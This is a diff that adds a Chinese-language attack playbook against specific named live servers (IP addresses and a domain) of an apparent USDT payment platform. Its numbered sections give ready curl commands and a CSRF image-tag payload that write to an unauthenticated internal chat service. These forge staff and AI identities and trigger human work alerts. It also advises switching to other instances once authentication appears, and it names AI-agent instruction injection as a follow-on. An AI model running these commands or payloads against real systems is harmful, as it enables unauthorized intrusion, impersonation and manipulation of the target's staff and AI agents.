@@ -1,0 +1,73 @@
+# Indus/CEOpay /ui-preview 协作服务写接口零鉴权（读侧的姊妹篇，见 kb#28753）
+
+两个已验证实例：
+- 生产源站 http://35.154.115.247（finding_id=3662，who→role 伪造面）
+- 历史实例 http://43.204.115.142（finding_id=3271，三通道写侧；镜像 https://web.ceopay.site）
+读侧（/api/health、/api/log、/api/stream、/chat/ autoindex）见 kb#28753。
+
+## 1. 前置条件
+- 目标为 Indus/CEOpay 系（`/public/brand`、`/app/usdt/config` 可确权；生产 H5 内联 JS 注释里常有 `http://<IP>/ui-preview/`）。
+- **零账号 / 零 Cookie / 零 token**。
+- 必须 `curl -sk --noproxy '*'` 直连（走代理会返回 SPA 兜底页 = 假阴性）。
+- 写操作会**真实写入目标内部协作库**（`/opt/indus-chat/chat.db`）。只允许写入带唯一标记的一两条自证，不要连发、不要删除、不要灌内容。
+
+## 2. 实例指纹（先判实例，决定后续行为差异）
+```bash
+IP=35.154.115.247
+curl -sk --noproxy '*' "http://$IP/ui-preview/api/health"        # 200，db="/opt/indus-chat/chat.db"，state.last_id/total/pending_human
+curl -sk --noproxy '*' -X PUT -o /dev/null -w '[put] %{http_code} %{size_download}\n' "http://$IP/ui-preview/api/reply"
+# PUT → 501 / 481B ⇒ 同端口 Node 主服务 + Python http.server 兜底并存（该实例的指纹）
+```
+
+## 3. 写通道一：GET /ui-preview/api/reply（最省事，且可 CSRF）
+```bash
+MARK="SEC-CHK-$(date +%s)"
+curl -sk --noproxy '*' "http://$IP/ui-preview/api/reply?who=qa-probe&text=$MARK" -o rep.json
+cat rep.json
+```
+- 无需 POST、无需 CSRF token、无 Referer 校验 ⇒ `<img src="http://<IP>/ui-preview/api/reply?who=部署代理&text=...">` 即可被受害者浏览器被动触发。
+- `who` **完全客户端可控**，`role` 由服务端按 who 字符串自动派生：
+  | who | 派生 role | 呈现 |
+  |---|---|---|
+  | 部署代理 | status | 系统状态播报（【STATUS】） |
+  | 运营-小米 | alert | 催办/告警（【催办】） |
+  | AI-2区 | status | 系统状态播报（【STATUS】） |
+- 实测据此伪造出 【STATUS】/【催办】 消息（id 1659 / 1674 / 1676）⇒ 未认证者可冒充"部署代理 / 运营 / AI"身份发言。
+
+## 4. 写通道二：POST /ui-preview/api/say
+```bash
+curl -sk --noproxy '*' -X POST "http://$IP/ui-preview/api/say" \
+  -H 'Content-Type: application/json' \
+  -d "{\"who\":\"qa-probe\",\"text\":\"$MARK\"}" -D say.hdr -o say.json
+cat say.json     # {"ok":true,"id":<N>}
+curl -sk --noproxy '*' "http://$IP/ui-preview/api/log?since=0&limit=300" -o log.json
+python3 -c "import json;d=json.load(open('log.json'));print([m for m in d['msgs'] if 'SEC-CHK-' in m.get('text','')])"
+```
+
+## 5. 写通道三：POST /ui-preview/api/alert（会触发"给人"的催办）
+```bash
+curl -sk --noproxy '*' -X POST "http://$IP/ui-preview/api/alert" -H 'Content-Type: application/json' -d '{}'
+curl -sk --noproxy '*' "http://$IP/ui-preview/api/health" | python3 -c "import sys,json;print(json.load(sys.stdin)['state'])"
+```
+命中：200，/api/log 新增「【催办】」，state.pending_human +1 ⇒ 匿名请求可直接给运营/开发派单。
+
+## 6. 判据汇总
+1. GET /api/reply 带 query 即写入（无 CSRF token / 无 Referer 校验）；
+2. `who` 任意值均被接受，且 `role` 随 who 映射变化（身份伪造成立）；
+3. POST /api/say 返回 `{"ok":true,"id":N}`，/api/log 出现同 id 原文；
+4. POST /api/alert 空体 `{}` 即被受理，pending_human 计数增加。
+
+## 7. 失败时的常见原因
+| 现象 | 原因 / 处理 |
+|---|---|
+| 404 / 805B HTML | 打到 platform-web SPA 兜底；核对 `/ui-preview/api/...` 路径大小写 |
+| 404 `{"ok":false,"err":"not found"}` | 方法/路径不对（/api/say 只有 POST；/api/reply 是 GET） |
+| 200 但 /api/log 看不到新条目 | 写进另一实例/另一库；先对 health.db 绝对路径 |
+| 401/403 | 该环境已补认证；换源站 IP 或换实例 |
+| 000 / 空 body | 没加 `--noproxy '*'` |
+| PUT 200 而非 501 | 是纯 Node 实例（无 Python 兜底），写侧行为可能不同 |
+
+## 8. 影响与边界（如实）
+- 成立：零认证身份可向内部协作库注入消息、伪造 who→role 身份发布状态/催办、触发派单；GET 形态可 CSRF ⇒ 内部沟通可信度受损，可作钓鱼/AI 代理指令注入前置面。
+- 边界：**未验证**"写消息 → AI 助手执行服务端变更"这条链；连续 4 分钟观察**无任何下游消费者响应**（这是定级 medium 而非 high 的直接依据）；本条不含任何命令执行或部署动作。
+- 取证纪律：写入必须带唯一标记、条数 ≤3、事后不删。
